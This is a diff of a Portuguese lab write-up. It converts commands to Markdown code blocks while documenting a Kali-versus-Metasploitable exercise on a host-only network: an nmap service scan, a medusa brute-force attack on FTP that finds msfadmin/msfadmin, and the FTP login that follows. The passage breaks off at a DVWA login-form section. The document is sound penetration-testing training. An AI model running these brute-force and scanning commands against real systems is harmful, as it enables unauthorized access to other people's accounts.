@@ -1,30 +1,38 @@
-# Configuração do Ambiente
 1. > Instalar e configurar duas máquinas virtuais, uma com Kali Linux para poder realizar os testes e a outra com Metaxploit 2 para servir de laboratório, sendo as duas máquinas em rede Host-Only para evitar exposição a redes externas. Por segurança, salvar uma snapshots das máquinas antes da execução para restaurar o laboratório limpo. Salvar um snapshot das duas máquinas para ter um ponto de reversão. Ao fim checar a conexão realizando um ping para o ip do Metasploitable.
 
-    ´´´ping -c 3 192.168.56.101´´´
+    ```bash
+    ping -c 3 192.168.56.101
+    ```
 
 2. > Mapear as portas que estão abertas no Metaxploit:
 
+    ```bash
     nmap -sV -p 21,22,80,445,139 192.168.56.101
-    
+    ```
+
 # Força bruta em FTP
 1. > Utilizar o medusa em conjunto com users.txt e pass.txt para tentar fazer um ataque de força bruta:
  
+    ```bash
     medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
+    ```
 
 2. > Resultado:
 
+    ```bash
     2026-12-19 05:30:20 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
-
+    ```
+    
 3. > Com a credencial em mãos utilizar as credenciais do usuário msfadmin e senha msfadmin para acessar o FTP:
 
-    ftp 192.168.56.101 
+    ```bash
+    ftp 192.168.56.101
 
     Name (192.168.56.101:kali): msfadmin
     331 Please specify the password.
     Password: msfadmin
     230 Login successful.
-
+    ```
 # Formulário Web (DVWA)
 1. > Agora, utilizando o endereço http://192.168.56.101/dvwa/login.php como próximo laboratório e analisando as requisições e os campos de login:
 
